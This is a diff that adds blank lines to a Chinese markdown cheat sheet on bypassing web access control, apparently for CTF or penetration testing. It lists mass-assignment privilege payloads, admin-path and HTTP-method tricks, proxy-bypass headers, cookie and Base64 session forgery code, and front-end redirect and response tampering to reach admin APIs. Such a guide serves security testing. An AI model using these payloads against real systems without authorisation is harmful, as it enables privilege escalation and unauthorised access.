@@ -3,6 +3,7 @@
 ## Mass Assignment 完整字段清单
 
 ### 权限字段（逐个测试，每次只加一个）
+
 ```json
 {"role":"admin"}
 {"is_admin":true}
@@ -17,6 +18,7 @@
 ```
 
 ### 非权限但有用的字段
+
 ```json
 {"balance":999999}
 {"verified":true}
@@ -25,18 +27,23 @@
 ```
 
 ### 框架惯例字段名
+
+
 - **Django**: `is_staff`, `is_superuser`, `groups`
 - **Rails**: `admin`, `role`
 - **Laravel**: `is_admin`, `role_id`
 - **Spring**: `authorities`, `roles`
 
 ### 字段名发现方法
+
+
 1. `GET /api/users/me` 响应中暴露的字段
 2. Swagger/OpenAPI 文档的字段定义
 3. 发送无效值触发错误信息（`"role" must be one of: user, admin, superadmin`）
 4. 框架惯例猜测
 
 ## 管理端点直接访问
+
 ```
 GET /admin → 403? → 试 /admin/ (trailing slash)
 GET /Admin → 200? (大小写)
@@ -47,6 +54,7 @@ GET /dashboard → 200?
 ## HTTP 方法与 Header 篡改
 
 ### 方法切换
+
 ```
 GET /admin/flag → 403
 POST /admin/flag → 200?
@@ -55,6 +63,7 @@ PATCH /admin/flag → 200?
 ```
 
 ### 特殊 Header（绕过反向代理路径限制）
+
 ```
 X-Original-URL: /admin/flag
 X-Rewrite-URL: /admin/flag
@@ -65,6 +74,7 @@ X-Custom-IP-Authorization: 127.0.0.1
 ## Cookie/Session 篡改
 
 ### 明文 Cookie
+
 ```
 role=user → role=admin
 admin=0 → admin=1
@@ -72,6 +82,7 @@ is_logged_in=false → is_logged_in=true
 ```
 
 ### Base64 编码 Cookie
+
 ```python
 import base64
 cookie = base64.b64decode("eyJ1c2VyIjoiZ3Vlc3QiLCJyb2xlIjoidXNlciJ9")
@@ -80,6 +91,7 @@ new_cookie = base64.b64encode(b'{"user":"guest","role":"admin"}')
 ```
 
 ### Flask Session
+
 Flask session 是签名的 JSON（不加密）。如果获取到 `secret_key` → 可伪造任意 session。
 JWT 篡改参考 `jwt-attack-methodology`。
 
@@ -92,6 +104,7 @@ JWT 篡改参考 `jwt-attack-methodology`。
 访问管理后台时，页面在一瞬间加载出管理界面，然后立即重定向到登录页。这说明前端 JS 已经加载了管理界面的所有代码和接口，只是被 JS 路由守卫拦截了。
 
 **利用方法**：
+
 1. 用代理拦截重定向响应包（302/301），不让浏览器跳转
 2. 等待管理后台的 JS 全部加载完成
 3. 从加载的 JS 中提取所有管理接口（用 urlfind / 熊猫头 等工具）
@@ -114,6 +127,7 @@ JWT 篡改参考 `jwt-attack-methodology`。
 **判断条件**：如果响应中没有返回 JWT/Token/Session 等后端鉴权凭据，说明鉴权逻辑完全在前端——响应篡改就有效。
 
 篡改后进入管理界面（虽然是"虚假"的登录状态），重点不是使用界面功能，而是：
+
 1. 界面加载了新的 JS → 从中提取管理 API 接口
 2. 直接测试这些 API 接口的未授权访问
 3. 界面可能展示了隐藏的功能入口
